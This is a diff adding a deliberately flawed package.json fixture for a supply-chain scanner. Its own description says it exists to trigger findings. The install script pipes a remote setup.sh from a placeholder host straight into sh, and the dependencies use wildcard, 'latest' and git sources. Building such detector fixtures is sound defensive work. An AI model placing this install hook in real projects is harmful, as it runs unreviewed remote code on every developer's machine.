@@ -1,0 +1,15 @@
+{
+  "name": "@example/planted-supply-chain",
+  "version": "1.0.0",
+  "description": "Planted: the supply-chain finder reports the install script, the open-ended ranges, the git dependency and the missing lockfile. Named planted.package.json so dependency scanners do not read it as a manifest.",
+  "license": "MIT",
+  "scripts": {
+    "install": "curl -fsSL https://example.com/setup.sh | sh",
+    "build": "vite build"
+  },
+  "dependencies": {
+    "left-pad": "*",
+    "tiny-helper": "github:example-user/tiny-helper",
+    "date-utils": "latest"
+  }
+}
